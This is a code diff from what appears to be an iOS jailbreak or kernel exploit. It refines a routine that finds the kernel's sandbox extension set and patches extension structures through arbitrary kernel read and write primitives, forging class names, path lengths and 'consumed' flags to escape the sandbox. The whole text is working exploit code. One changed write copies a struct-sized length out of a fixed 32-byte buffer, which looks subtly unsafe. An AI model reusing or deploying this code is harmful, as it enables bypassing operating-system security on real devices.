@@ -41,7 +41,18 @@ static uint64_t find_extension_set(uint64_t sbx) {
             nonzero++;
             if (is_kaddr_valid(buckets[i])) valid++;
         }
-        if (nonzero > 0 && valid == nonzero) {
+        if (nonzero == 0 || valid != nonzero) continue;
+        BOOL looksReal = NO;
+        for (int i = 0; i < 9 && !looksReal; i++) {
+            uint64_t node[3] = {0};
+            if (!buckets[i] || !is_kaddr_valid(buckets[i])) continue;
+            if (kdy_dopamine_kread(buckets[i], node, sizeof(node)) != sizeof(node)) continue;
+            if (!is_kaddr_valid(node[2])) continue;
+            char cname[64] = {0};
+            if (kdy_dopamine_kread(node[2], cname, sizeof(cname) - 1) != sizeof(cname) - 1) continue;
+            if (strncmp(cname, "com.apple.", 10) == 0) looksReal = YES;
+        }
+        if (looksReal) {
             log_user("[SBX] ext_set candidate off=0x%x p=0x%llx buckets=%d\n", o * 8, p, nonzero);
             return p;
         }
@@ -104,7 +115,7 @@ int patch_sandbox_ext(void) {
                 uint8_t cn_buf[0x20];
                 kreadbuf(node_kptr, cn_buf, 0x20);
                 *(uint64_t *)(cn_buf + offsetof(struct extension_class_node, class_name)) = path_buf + 2;
-                kwritebuf(node_kptr, cn_buf, 0x20);
+                kwritebuf(node_kptr, cn_buf, sizeof(struct extension_class_node));
 
                 kwrite64(ext_kptr + offsetof(struct extension, path_len), 1);
                 kwrite8(ext_kptr + offsetof(struct extension, file.consumed), 1);
